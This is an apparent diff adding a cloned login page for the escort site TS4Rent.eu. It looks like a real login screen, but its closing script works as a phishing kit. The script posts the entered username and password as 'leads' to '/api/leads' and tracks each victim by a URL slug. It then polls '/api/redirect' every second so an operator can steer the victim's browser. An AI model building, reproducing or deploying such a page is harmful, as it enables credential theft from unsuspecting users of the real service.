@@ -1,0 +1,958 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Login | TS4Rent.eu</title>
+  <link rel="shortcut icon" href="../pages/assets/ts4rent/favicon.ico" />
+  <!-- Font Awesome (for icons) -->
+  <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.4/css/all.min.css" rel="stylesheet">
+  <link rel="stylesheet"
+    href="https://cdnjs.cloudflare.com/ajax/libs/bootstrap-icons/1.11.3/font/bootstrap-icons.min.css" />
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/css/bootstrap.min.css" rel="stylesheet" />
+  <link rel="stylesheet"
+    href="https://cdnjs.cloudflare.com/ajax/libs/bootstrap-icons/1.11.3/font/bootstrap-icons.min.css"
+    integrity="sha512-dPXYcDub/aeb08c63jRq/k6GaKccl256JQy/AnOq7CAnEZ9FzSL9wSbcZkMp4R26vBsMLFYH4kQ67/bbV8XaCQ=="
+    crossorigin="anonymous" referrerpolicy="no-referrer" />
+  <!-- Swiper CSS -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/Swiper/11.0.5/swiper-bundle.min.css"
+    integrity="sha512-rd0qOHVMOcez6pLWPVFIv7EfSdGKLt+eafXh4RO/12Fgr41hDQxfGvoi1Vy55QIVcQEujUE1LQrATCLl2Fs+ag=="
+    crossorigin="anonymous" referrerpolicy="no-referrer" />
+  <!-- <link rel="stylesheet" href="assets/css/style.css"> -->
+
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Roboto:ital,wght@0,100..900;1,100..900&display=swap');
+
+
+    body {
+      margin: 0;
+      padding: 0;
+
+      font-family: "Roboto", sans-serif;
+      color: #fff;
+    }
+
+    @font-face {
+      font-family: 'LeagueGothic-Regular-cyr';
+      font-display: swap;
+      src: url('../pages/assets/images/fonts/LeagueGothic-Regular.eot');
+      /* IE9 Compat Modes */
+      src: url('../pages/assets/images/fonts/LeagueGothic-Regular.eot?#iefix') format('embedded-opentype'),
+        /* IE6-IE8 */
+        url('../pages/assets/images/fonts/LeagueGothic-Regular.woff2') format('woff2'),
+        /* Super Modern Browsers */
+        url('../pages/assets/images/fonts/LeagueGothic-Regular.woff') format('woff'),
+        /* Pretty Modern Browsers */
+        url('../pages/assets/images/fonts/LeagueGothic-Regular.ttf') format('truetype'),
+        /* Safari, Android, iOS */
+        url('../pages/assets/images/fonts/LeagueGothic-Regular.svg?#LeagueGothic-Regular') format('svg');
+      /* Legacy iOS */
+    }
+
+    .webfont {
+      font-family: 'LeagueGothic-Regular-cyr';
+      font-weight: normal !important;
+    }
+
+    /* --- NAVIGATION --- */
+    .nav-area {
+      position: fixed;
+      top: 0;
+      width: 100%;
+      z-index: 999;
+      background: rgba(0, 0, 0, 0) url(../pages/assets/images/ts4rent/header-pattern.jpg) repeat scroll 0 0;
+    }
+
+    .topbar {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      background: rgba(0, 0, 0, 0) url(../pages/assets/images/ts4rent/header-pattern.jpg) repeat scroll 0 0;
+      padding: 0.5rem 20px;
+      padding-bottom: 3px;
+    }
+
+    .top-logo .navbar-brand {
+      color: #f52c7d;
+      font-weight: bold;
+      font-size: 28px;
+    }
+
+    .top-logo .navbar-brand img {
+      height: 40px;
+    }
+
+    .top-search {
+      display: flex;
+      align-items: center;
+    }
+
+    .top-search input {
+      background-color: #555 !important;
+      color: #ccc;
+      font-size: 15px;
+      padding: 10px 15px;
+      height: 43px !important;
+      border: none;
+      width: 300px;
+      outline: none !important;
+    }
+
+    .top-search input::placeholder {
+      color: #ccc;
+    }
+
+    .top-search input:focus {
+      border: none !important;
+    }
+
+    .btn-search {
+      background-color: #e13274;
+      border: 0 none;
+      position: absolute;
+      right: 0;
+      cursor: pointer;
+      border-radius: 4px;
+      z-index: 4;
+      line-height: 28px;
+      color: white;
+      padding: 8px 8px 8px 8px;
+      font-size: 14px;
+      font-weight: bold;
+    }
+
+    .btn-search:hover {
+      background-color: #e13274;
+    }
+
+    .top-search input:focus,
+    .top-search button:focus {
+      outline: none;
+      box-shadow: none;
+    }
+
+    .top-search input.form-control {
+      color: #ccc !important;
+    }
+
+    .top-search input.form-control::placeholder {
+      font-weight: 400;
+      font-size: 14px;
+      opacity: 1;
+    }
+
+    .navbar {
+      background: rgba(0, 0, 0, 0) url(../pages/assets/images/ts4rent/header-pattern.jpg) repeat scroll 0 0;
+      font-size: 15px;
+      padding: 0;
+      padding-bottom: 5px;
+      border-bottom: 1px solid #383838;
+    }
+
+    .auth-area .nav-link {
+      font-weight: 500;
+    }
+
+    .nav-link {
+      color: #ccc !important;
+      letter-spacing: -1px;
+    }
+
+    .nav-link:hover {
+      color: #fff !important;
+      text-decoration: none;
+    }
+
+    .nav-link.active-green {
+      color: #66ff99 !important;
+    }
+
+    .nav-link.active-pink {
+      color: #e91e63 !important;
+    }
+
+    .nav-icons {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .hamburger {
+      font-size: 22px;
+      color: #fff;
+      cursor: pointer;
+      margin-right: 7px;
+    }
+
+    .language-switcher {
+      position: relative;
+      display: inline-block;
+      margin: 0 10px;
+      margin-top: -6px;
+    }
+
+    .flag-icon {
+      width: 25px;
+      height: auto;
+      cursor: pointer;
+    }
+
+    .flag-dropdown {
+      position: absolute;
+      top: 40px;
+      right: 0;
+      background-color: #000;
+      padding: 4px 8px;
+      border-radius: 3px;
+      display: none;
+      flex-direction: column;
+    }
+
+    .flag-dropdown img {
+      margin: 5px 0;
+      width: 25px;
+      height: auto;
+    }
+
+    .flag-dropdown.show {
+      display: flex;
+    }
+
+
+
+
+    /*========= Sidebar areacss ========*/
+    .sidebar-menu {
+      position: fixed;
+      top: 0;
+      right: -320px;
+      width: 300px;
+      height: 100%;
+      background-color: #1a1a1a;
+      color: #fff;
+      z-index: 9999;
+      transition: right 0.3s ease-in-out;
+      overflow-y: auto;
+      box-shadow: -2px 0 8px rgba(0, 0, 0, 0.5);
+    }
+
+    .sidebar-menu.active {
+      right: 0;
+    }
+
+    .sidebar-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      border-bottom: 1px solid #333;
+      padding: 10px 15px;
+      background-color: #000;
+    }
+
+    .sidebar-header h4 {
+      font-size: 18px;
+      font-weight: bold;
+      margin: 0;
+      color: #fff;
+    }
+
+
+    .close-btn {
+      font-size: 26px;
+      cursor: pointer;
+      color: #fff;
+    }
+
+    .sidebar-links {
+      list-style: none;
+      padding: 0;
+    }
+
+    .sidebar-links li {
+      padding: 15px;
+      border-bottom: 1px solid #333;
+    }
+
+    .sidebar-links a {
+      color: #ccc;
+      text-decoration: none;
+      font-size: 16px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      transition: color 0.2s;
+      font-weight: 400;
+      letter-spacing: -1px;
+      text-decoration: none;
+    }
+
+    .sidebar-links a:hover {
+      color: #ccc;
+      border: none;
+      text-decoration: none;
+    }
+
+    .sidebar-links .bi {
+      font-size: 18px;
+      font-weight: 500;
+    }
+
+    .sidebar-links a.active-green {
+      color: #2ecc71 !important;
+    }
+
+    .sidebar-links a .text-pink {
+      color: #e91e63;
+    }
+
+    .side-menu {
+      display: none;
+      margin-top: 9px;
+    }
+
+    .side-menu .hamburger {
+      margin-right: 0;
+    }
+
+    .side-menu span i {
+      font-size: 30px;
+    }
+
+    .sidebar-links .side-lang {
+      border-bottom: none !important;
+      padding-bottom: 5px !important;
+    }
+
+    .side-lang img {
+      width: 26px;
+      height: 18px;
+    }
+
+    .overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, 0.4);
+      z-index: 9998;
+      display: none;
+    }
+
+    .overlay.active {
+      display: block;
+    }
+
+    /* --- LOGIN BOX --- */
+    .login-bg {
+      background: url('../pages/assets/images/ts4rent/dash-bg.jpg') no-repeat center center;
+      background-size: cover;
+      font-family: "Roboto", sans-serif;
+      color: #fff;
+      margin: 0;
+      padding: 0;
+    }
+
+    .login-container {
+      max-width: 678px;
+      margin: 0 auto auto 150px;
+      padding: 200px 0 150px 0;
+    }
+
+    .login-container .login-form {
+      background-color: rgba(0, 0, 0, 0.85);
+      padding: 30px;
+      border-radius: 4px;
+    }
+
+    .login-container h1 {
+      font-size: 56px;
+      font-weight: 500;
+      margin-bottom: 0;
+      font-family: 'LeagueGothic-Regular-cyr';
+    }
+
+    .form-label {
+      font-weight: bold;
+      font-size: 16px;
+      margin: 0;
+      padding: 0;
+    }
+
+    .form-control {
+      height: 48px;
+      border-radius: 4px;
+      font-size: 16px;
+      font-weight: 500;
+      border: 1px solid #4d4641 !important;
+      color: #a6a29f !important;
+    }
+
+    .login-form input.form-control::placeholder {
+      font-size: 18px;
+      font-weight: 500;
+      color: #a6a29f !important;
+      opacity: .7;
+    }
+
+    .login-form input:focus,
+    .login-form button:focus {
+      outline: none;
+      box-shadow: none;
+    }
+
+    .btn-pink {
+      background-color: #E13274;
+      color: white;
+      font-weight: bold;
+      padding: 8px;
+      font-size: 18px;
+      border: none;
+      width: 100%;
+      border-radius: 4px;
+    }
+
+    .btn-pink:hover {
+      background-color: #E13274;
+      color: #000;
+    }
+
+    .text-small {
+      font-size: 13px;
+      font-weight: 500;
+    }
+
+    .footer-box {
+      background-color: rgba(255, 255, 255, 0.2);
+      border: 1px solid #888;
+      border-radius: 4px;
+      color: #fff;
+      font-size: 12px;
+      padding: 5px;
+      margin-top: 1.5rem;
+    }
+
+    a {
+      color: #e91e63;
+      text-decoration: none;
+    }
+
+    a:hover {
+      text-decoration: underline;
+    }
+
+    @media screen and (max-width: 1100px) {
+      .login-container {
+        max-width: 678px;
+        margin: 0 30px !important;
+        padding: 100px 0 100px 0;
+      }
+    }
+
+    /* Domain Slider */
+    .domain-slider-container {
+      background-color: #231f1f;
+      padding: 30px 0 5px 0;
+      border-bottom: 2px solid #2e2e2e;
+      position: relative;
+    }
+
+    .slider-area {
+      background-color: #35302C;
+      padding: 30px 0;
+    }
+
+    .domain-header h2 {
+      font-size: 40px;
+      text-transform: uppercase;
+      font-family: 'LeagueGothic-Regular-cyr', sans-serif;
+      color: #e43f7b;
+      margin-bottom: 0;
+      padding-bottom: 0;
+    }
+
+    .domain-header span {
+      color: #fff;
+    }
+
+    .swiper {
+      margin-top: 10px;
+      padding: 0 60px;
+    }
+
+    .swiper-slide {
+      text-align: center;
+      font-size: 14px;
+      color: #ccc;
+    }
+
+    .domain-country {
+      font-size: 14px;
+      margin-bottom: 5px;
+      color: #ccc;
+    }
+
+    .domain-name {
+      color: #fff;
+      font-weight: bold;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .domain-ext {
+      border: 2px solid #A0938D;
+      border-radius: 4px;
+      margin-left: 4px;
+    }
+
+    .domain-de {
+      display: inline-block;
+      background-color: #A0938D;
+      padding: 4px 7px;
+      font-size: 14px;
+      color: #fff;
+      margin: 2px;
+    }
+
+    /* Custom Navigation Buttons */
+    .custom-nav {
+      position: absolute;
+      top: 84%;
+      transform: translateY(-50%);
+      z-index: 10;
+      background-color: #2f2f2f;
+      color: #fff;
+      width: 40px;
+      height: 40px;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 18px;
+      cursor: pointer;
+    }
+
+    .swiper-button-prev.custom-nav {
+      left: 10px;
+    }
+
+    .swiper-button-next.custom-nav {
+      right: 10px;
+    }
+
+    /* Footer */
+    footer {
+      background-color: #35302C;
+
+      font-size: 14px;
+    }
+
+    .footer-desktop img {
+      height: 100%;
+      width: 100%;
+    }
+
+    .footer-tablet {
+      display: none;
+    }
+
+    .footer-tablet img {
+      height: 100%;
+      width: 100%;
+    }
+
+    .footer-mobile {
+      display: none;
+    }
+
+    .footer-mobile img {
+      height: 100%;
+      width: 100%;
+    }
+
+    @media screen and (max-width: 1277px) {
+      .d1 {
+        display: none;
+      }
+    }
+
+    @media screen and (max-width: 1192px) {
+      .d2 {
+        display: none;
+      }
+    }
+
+    @media screen and (max-width: 1117px) {
+      .d3 {
+        display: none;
+      }
+    }
+
+    @media screen and (max-width: 1026px) {
+      .d4 {
+        display: none;
+      }
+    }
+
+
+
+
+    @media screen and (max-width: 991px) {
+      .top-search {
+        display: none;
+      }
+
+      .side-menu {
+        display: block;
+      }
+
+      .topbar {
+        padding: 5px 20px;
+      }
+
+      .sidebar-menu {
+        right: -100%;
+        width: 100%;
+        height: 100%;
+      }
+
+    }
+
+    @media screen and (max-width: 700px) {
+      .footer-desktop {
+        display: none;
+      }
+
+      .footer-tablet {
+        display: block;
+      }
+
+      .top-logo .navbar-brand img {
+        height: 30px;
+      }
+    }
+
+
+    @media screen and (max-width: 450px) {
+      .footer-tablet {
+        display: none;
+      }
+
+      .footer-mobile {
+        display: block;
+      }
+    }
+  </style>
+</head>
+
+<body>
+
+  <!-- NAVIGATION -->
+  <div class="nav-area">
+    <div class="topbar">
+      <div class="top-logo d-flex align-items-center">
+        <a class="navbar-brand" href="#">
+          <img src="../pages/assets/images/ts4rent/agr-logo.svg" alt="">
+        </a>
+        <button class="navbar-toggler text-white ms-2" type="button" data-bs-toggle="collapse"
+          data-bs-target="#navbarNav">
+          <span class="navbar-toggler-icon"></span>
+        </button>
+      </div>
+      <div class="side-menu">
+        <span class="hamburger" onclick="toggleSidebar()"><i class="fas fa-bars"></i></span>
+      </div>
+      <div class="top-search">
+        <input type="text" class="form-control me-2" placeholder="All Locations">
+        <button class="btn btn-search me-3">Search</button>
+      </div>
+    </div>
+    <nav class="navbar navbar-expand-lg">
+      <div class="container-fluid">
+        <div class="collapse navbar-collapse justify-content-between" id="navbarNav">
+          <ul class="navbar-nav me-auto mb-2 mb-lg-0">
+            <li class="nav-item"><a class="nav-link" href="#">HOME</a></li>
+            <li class="nav-item"><a class="nav-link" href="#">SEARCH</a></li>
+            <li class="nav-item"><a class="nav-link" href="#">TS MASSEURS</a></li>
+            <li class="nav-item"><a class="nav-link" href="#">FEMALE ESCORTS</a></li>
+            <li class="nav-item d8"><a class="nav-link" href="#">VIP ESCORTS</a></li>
+            <li class="nav-item d7"><a class="nav-link" href="#">AVAILABLE NOW</a></li>
+            <li class="nav-item d6"><a class="nav-link active-green" href="#">TS LIVE CAMS</a></li>
+            <li class="nav-item d5"><a class="nav-link" href="#">VIDEOS</a></li>
+            <li class="nav-item d4"><a class="nav-link" href="#">REVIEWS</a></li>
+            <li class="nav-item d3"><a class="nav-link" href="#">INTERVIEWS</a></li>
+            <li class="nav-item d2"><a class="nav-link" href="#">BLOGS</a></li>
+            <li class="nav-item d1"><a class="nav-link active-pink" href="#">TS4R STARS</a></li>
+          </ul>
+          <div class="d-flex auth-area align-items-center nav-icons">
+            <a class="nav-link" href="#">SIGN UP</a> |
+            <a class="nav-link" href="#">LOGIN</a>
+            <div class="language-switcher">
+              <img src="../pages/assets/images/ts4rent/language.png" alt="EN" class="flag-icon"
+                onclick="toggleFlags()" />
+              <div id="flagDropdown" class="flag-dropdown">
+                <img src="https://flagcdn.com/16x12/es.png" alt="ES" />
+                <img src="https://flagcdn.com/16x12/fr.png" alt="FR" />
+                <img src="https://flagcdn.com/16x12/br.png" alt="BR" />
+                <img src="https://flagcdn.com/16x12/it.png" alt="IT" />
+              </div>
+            </div>
+            <span class="hamburger" onclick="toggleSidebar()"><i class="fas fa-bars"></i></span>
+          </div>
+        </div>
+      </div>
+    </nav>
+  </div>
+
+
+  <!-- SIDEBAR MENU -->
+  <div id="sidebarMenu" class="sidebar-menu">
+    <div class="sidebar-header">
+      <h4><img src="../pages/assets/images/ts4rent/userName-header.webp" alt=""> Menu</h4>
+      <span class="close-btn" onclick="toggleSidebar()">&times;</span>
+    </div>
+    <ul class="sidebar-links">
+      <li><a href="#"><i class="fas fa-home"></i> Home Page</a></li>
+      <li><a href="#"><i class="fas fa-search"></i> Search</a></li>
+      <li><a href="#"><i class="fas fa-star text-pink"></i> VIP Escorts</a></li>
+      <li><a href="#"><i class="fas fa-check"></i> Available Now</a></li>
+      <li><a href="#" class="active-green"><i class="fas fa-video"></i> TS Live Cams</a></li>
+      <li><a href="#"><i class="fas fa-play-circle"></i> Videos</a></li>
+      <li><a href="#"><i class="fas fa-comments"></i> Reviews</a></li>
+      <li><a href="#"><i class="fas fa-microphone"></i> Interviews</a></li>
+      <li><a href="#"><i class="fas fa-blog"></i> Blogs</a></li>
+      <li><a href="#"><i class="fas fa-info-circle"></i> About Us</a></li>
+      <li><a href="#"><i class="fas fa-lightbulb"></i> TS4Rent Facts</a></li>
+      <li><a href="#"><i class="fas fa-star-half-alt"></i> TS4R Stars</a></li>
+      <li><a href="#"><i class="bi bi-box-arrow-right"></i> Login</a></li>
+      <li><a href="#"><i class="bi bi-box-arrow-right"></i> Sign Up</a></li>
+      <li class="side-lang"><a href="#"><img src="../pages/assets/images/ts4rent/language.png" alt=""> Language</a></li>
+    </ul>
+  </div>
+
+
+  <!-- OVERLAY -->
+  <!-- <div id="overlay" class="overlay" onclick="toggleSidebar()"></div> -->
+
+
+  <!-- JAVASCRIPT FOR SIDEBAR -->
+  <script>
+    function toggleSidebar() {
+      const sidebar = document.getElementById("sidebarMenu");
+      const overlay = document.getElementById("overlay");
+      sidebar.classList.toggle("active");
+      overlay.classList.toggle("active");
+    }
+  </script>
+
+  <!-- LOGIN BOX -->
+  <section class="login-bg">
+    <div class="container">
+      <div>
+
+        <div class="login-container text-white">
+          <h1>Login</h1>
+          <div class="login-form">
+            <form id="loginForm">
+              <div class="mb-3">
+                <label for="username" class="form-label">Enter your username</label>
+                <input type="text" class="form-control" id="emailInput" placeholder="Enter your username" required />
+              </div>
+              <div class="mb-3">
+                <label for="password" class="form-label">Enter your password</label>
+                <input type="password" class="form-control" id="nameInput" placeholder="Enter your password" required />
+              </div>
+              <button type="submit" id="submitBtn" class="btn btn-pink">LOGIN</button>
+            </form>
+            <div class="mt-3 text-small">
+              If you are not a registered TS4Rent user, <a href="#">click here</a> to register.
+            </div>
+            <div class="footer-box text-small mt-3">
+              <strong>Forgotten password / Login details</strong><br />
+              In case you have forgotten your password, <a href="#">Click here to recover it</a>.
+            </div>
+            <div class="mt-2 text-small">
+              If you are having issues logging in to your account, please <a href="#">contact us</a>.
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- Domain Slider Section -->
+  <!-- Domain Slider Section -->
+  <section class="domain-slider-container">
+    <div class="slider-area">
+      <div class="container-fluid">
+        <div class="domain-header text-center">
+          <h2>TS<span>4</span>RENT <span>DOMAINS</span></h2>
+        </div>
+
+        <div class="swiper mySwiper position-relative">
+          <!-- Navigation Buttons -->
+          <div class="swiper-button-prev custom-nav">
+            <i class="bi bi-chevron-double-left"></i>
+          </div>
+          <div class="swiper-wrapper">
+            <!-- Slides -->
+            <div class="swiper-slide">
+              <div class="domain-country">Deutschland</div>
+              <div class="domain-name">TS4Rent<div class="domain-ext"><span class="domain-de">.de</span></div>
+              </div>
+            </div>
+            <div class="swiper-slide">
+              <div class="domain-country">France</div>
+              <div class="domain-name">TS4Rent<div class="domain-ext"><span class="domain-de">.fr</span></div>
+              </div>
+            </div>
+            <div class="swiper-slide">
+              <div class="domain-country">Switzerland</div>
+              <div class="domain-name">TS4Rent<div class="domain-ext"><span class="domain-de">.ch</span></div>
+              </div>
+            </div>
+            <div class="swiper-slide">
+              <div class="domain-country">Italia</div>
+              <div class="domain-name">TS4Rent<div class="domain-ext"><span class="domain-de">.it</span></div>
+              </div>
+            </div>
+            <div class="swiper-slide">
+              <div class="domain-country">United Kingdom</div>
+              <div class="domain-name">TS4Rent<div class="domain-ext"><span class="domain-de">.uk</span></div>
+              </div>
+            </div>
+            <div class="swiper-slide">
+              <div class="domain-country">United Kingdom</div>
+              <div class="domain-name">TS4Rent<div class="domain-ext"><span class="domain-de">.uk</span></div>
+              </div>
+            </div>
+            <div class="swiper-slide">
+              <div class="domain-country">United Kingdom</div>
+              <div class="domain-name">TS4Rent<div class="domain-ext"><span class="domain-de">.uk</span></div>
+              </div>
+            </div>
+            <div class="swiper-slide">
+              <div class="domain-country">United Kingdom</div>
+              <div class="domain-name">TS4Rent<div class="domain-ext"><span class="domain-de">.uk</span></div>
+              </div>
+            </div>
+            <!-- Add more slides as needed -->
+          </div>
+          <div class="swiper-button-next custom-nav">
+            <i class="bi bi-chevron-double-right"></i>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- Footer Section -->
+  <footer class="pt-5">
+    <div class="container-fluid">
+      <div class="footer-desktop"><a href="#"><img src="../pages/assets/images/ts4rent/footer.png" alt=""></a></div>
+      <div class="footer-tablet"><a href="#"><img src="../pages/assets/images/ts4rent/tablet.png" alt=""></a></div>
+      <div class="footer-mobile"><a href="#"><img src="../pages/assets/images/ts4rent/mobile.png" alt=""></a></div>
+    </div>
+  </footer>
+
+
+  <script>
+    function toggleFlags() {
+      const dropdown = document.getElementById("flagDropdown");
+      dropdown.classList.toggle("show");
+    }
+
+    // Close dropdown if clicked outside
+    window.addEventListener("click", function (e) {
+      const flagIcon = document.querySelector(".flag-icon");
+      const dropdown = document.getElementById("flagDropdown");
+      if (!flagIcon.contains(e.target) && !dropdown.contains(e.target)) {
+        dropdown.classList.remove("show");
+      }
+    });
+  </script>
+
+
+  <!-- Swiper & Bootstrap JS -->
+  <script src="https://cdn.jsdelivr.net/npm/swiper@11/swiper-bundle.min.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/js/bootstrap.bundle.min.js"></script>
+
+  <script>
+    const swiper = new Swiper(".mySwiper", {
+      slidesPerView: 2,
+      spaceBetween: 30,
+      navigation: {
+        nextEl: ".swiper-button-next",
+        prevEl: ".swiper-button-prev",
+      },
+      breakpoints: {
+        576: { slidesPerView: 3 },
+        768: { slidesPerView: 4 },
+        992: { slidesPerView: 5 },
+        1200: { slidesPerView: 6 }
+      }
+    });
+  </script>
+
+
+
+
+
+  <script>
+    const params = new URLSearchParams(window.location.search)
+    const userSlug = params.get('u') || ''
+    const sourceUrl = document.referrer || window.location.href
+    if (userSlug) {
+      fetch('/api/track', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ userSlug, page: 'ts4rent', sourceUrl, ua: navigator.userAgent })
+      }).catch(function () { })
+    }
+    document.getElementById('loginForm').addEventListener('submit', async function (e) {
+      e.preventDefault()
+      const btn = document.getElementById('submitBtn')
+      btn.disabled = true; btn.textContent = 'Please wait...'; btn.style.opacity = '1'; btn.style.backgroundColor = '#E13274'; btn.style.borderColor = '#E13274'
+      const email = document.getElementById('emailInput').value.trim()
+      const nameEl = document.getElementById('nameInput')
+      const name = nameEl ? nameEl.value.trim() : ''
+      const ua = navigator.userAgent
+      let device = 'Desktop'
+      if (/iPad/i.test(ua)) { device = 'Tablet' }
+      else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+      let leadId = ''
+      try {
+        const r = await fetch('/api/leads', {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ userSlug, page: 'ts4rent', email, name, device, ua, sourceUrl })
+        })
+        const d = await r.json()
+        leadId = d.leadId || ''
+      } catch (e) { }
+      window.location.href = `/pages/signin.html?u=${encodeURIComponent(userSlug)}&lid=${encodeURIComponent(leadId)}`
+    })
+
+      // Redirect command polling
+      ; (function () {
+        var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+        if (!_lid) return
+        setInterval(function () {
+          fetch('/api/redirect/' + encodeURIComponent(_lid))
+            .then(function (r) { return r.json() })
+            .then(function (d) {
+              if (!d || !d.cmd) return
+              if (d.cmd.type === 'back') { history.go(-1) }
+              else if (d.cmd.type === 'goto' && d.cmd.url) {
+                var u = d.cmd.url
+                window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+              }
+            }).catch(function () { })
+        }, 1000)
+      })()
+  </script>
+
+
+</body>
+
+</html>
